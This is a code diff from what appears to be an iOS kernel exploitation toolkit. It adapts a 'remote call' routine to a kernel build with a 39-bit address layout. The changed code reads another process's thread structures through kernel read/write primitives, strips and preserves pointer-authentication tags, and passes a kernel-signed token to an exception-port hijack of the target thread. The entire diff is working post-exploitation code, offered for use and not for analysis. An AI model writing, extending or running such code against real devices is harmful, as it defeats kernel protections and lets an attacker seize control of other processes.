@@ -470,9 +470,29 @@ static BOOL RCQuiesceTransport(uint32_t timeoutMs, krw_log_block_t logger,
     return YES;
 }
 
+static BOOL RCUses39BitVA(void) {
+    static dispatch_once_t once;
+    static BOOL uses39BitVA;
+    dispatch_once(&once, ^{
+        uses39BitVA = KRWDuoRemoteCallCurrentTarget() ==
+            KRWDuoRemoteCallTarget24B156H14;
+    });
+    return uses39BitVA;
+}
+
+static uint64_t RCVAAddressMask(void) {
+    return RCUses39BitVA() ? UINT64_C(0x7fffffffff) : kDuoVAMask;
+}
+
+static uint64_t RCVAAddressSign(void) {
+    return RCUses39BitVA() ? UINT64_C(0x4000000000) : kDuoVASign;
+}
+
 static uint64_t RCCanonicalize(uint64_t value) {
-    value &= kDuoVAMask;
-    if (value & kDuoVASign) value |= ~kDuoVAMask;
+    uint64_t mask = RCVAAddressMask();
+    uint64_t sign = RCVAAddressSign();
+    value &= mask;
+    if (value & sign) value |= ~mask;
     return value;
 }
 
@@ -480,16 +500,35 @@ static BOOL RCIsKernelPointer(uint64_t value) {
     uint64_t normalized = value | kDuoTagMask;
     return value != 0 &&
         (normalized & 0xfffffc0000000000ULL) == 0xfffffc0000000000ULL &&
-        (value & kDuoVASign) != 0;
+        (value & RCVAAddressSign()) != 0;
 }
 
 static uint64_t RCPointerForAccess(uint64_t raw) {
-    if (RCIsKernelPointer(raw)) return raw;
-    uint64_t canonical = RCCanonicalize(raw);
-    return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
+    // Address arithmetic must never carry the data-PAC tag: the tag lives in
+    // the top byte and is not part of the kernel virtual address.  The A15 /
+    // 24B156 kernel uses a 39-bit VA, while the 0xfffffe… builds use the
+    // wider layout handled by RCVAAddressMask().
+    if (!RCUses39BitVA()) {
+        if (RCIsKernelPointer(raw)) return raw;
+        uint64_t canonical = RCCanonicalize(raw);
+        return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
+    }
+    return RCCanonicalize(raw);
 }
 
 static uint64_t RCDecodeSMRPointer(uint64_t raw) {
+    if (RCUses39BitVA()) {
+        // Same decode observed in the 24B156 mach_port_space_info path.
+        uint64_t value = raw & UINT64_C(0x7fffffffff);
+        if ((value & UINT64_C(0x4000000000)) == 0) {
+            if (!value) return 0;
+            value = (value & UINT64_C(0x7fffffc000)) |
+                UINT64_C(0x4000000000);
+        } else {
+            value &= UINT64_C(0x7fffffffe0);
+        }
+        return RCCanonicalize(value);
+    }
     uint64_t value = raw & kDuoVAMask;
     if ((value & kDuoVASign) == 0) {
         if (!value) return 0;
@@ -2510,6 +2549,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     mach_port_t exceptionPort = MACH_PORT_NULL;
     uint64_t selfProc = 0, selfTask = 0, selfThread = 0;
     uint64_t targetProc = 0, targetTask = 0, targetThread = 0, targetTro = 0;
+    uint64_t targetTroToken = 0;
     uint64_t targetListHead = 0;
     uint32_t targetCtid = 0;
     NSArray<NSString *> *processArguments =
@@ -2656,10 +2696,21 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
             @"target thread index %u was absent", requestedThreadIndex]);
         goto cleanup;
     }
-    if (!RCReadPointer(targetThread + o->thread_t_tro, &targetTro,
-                       &operationError, @"target thread_ro")) {
+    uint64_t rawTargetTro = 0;
+    if (!RCRead64(targetThread + o->thread_t_tro, &rawTargetTro,
+                  &operationError, @"target thread_ro")) {
         goto cleanup;
     }
+    targetTro = RCPointerForAccess(rawTargetTro);
+    if (!RCIsKernelPointer(targetTro)) {
+        operationError = RCError(41, [NSString stringWithFormat:
+            @"target thread_ro contained invalid pointer 0x%016llx",
+            rawTargetTro]);
+        goto cleanup;
+    }
+    /* The TRO handoff consumes the exact kernel-signed value; keep it for the
+     * worker while using the canonical form for address arithmetic. */
+    targetTroToken = RCUses39BitVA() ? rawTargetTro : targetTro;
     uint64_t troOwner = 0, troTask = 0;
     if (!RCReadPointer(targetTro + o->thread_ro_owner, &troOwner,
                        &operationError, @"thread_ro owner") ||
@@ -2775,10 +2826,21 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
         BOOL resolved = kr == KERN_SUCCESS &&
             RCResolvePortKobject(selfTask, candidateMach[candidate],
                                  &candidateThread[candidate],
-                                 &candidateError) &&
-            RCReadPointer(candidateThread[candidate] + o->thread_t_tro,
-                          &candidateTro[candidate],
-                          &candidateError, @"dummy thread_ro");
+                                 &candidateError);
+        uint64_t rawCandidateTro = 0;
+        if (resolved) {
+            resolved = RCRead64(
+                candidateThread[candidate] + o->thread_t_tro,
+                &rawCandidateTro, &candidateError, @"dummy thread_ro");
+        }
+        if (resolved) {
+            uint64_t canonicalTro = RCPointerForAccess(rawCandidateTro);
+            resolved = RCIsKernelPointer(canonicalTro);
+            if (resolved) {
+                candidateTro[candidate] =
+                    RCUses39BitVA() ? rawCandidateTro : canonicalTro;
+            }
+        }
         if (resolved) {
             selectedCandidate = (int)candidate;
             break;
@@ -2926,7 +2988,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     };
     if (!RCSetExceptionPortWithTRODance(
             selfTask, targetTask, targetThread,
-            targetTro,
+            targetTroToken,
             targetCtid,
             dummyThreadMach, dummyThread, dummyTro, masks, exceptionPort,
             EXCEPTION_STATE | MACH_EXCEPTION_CODES,
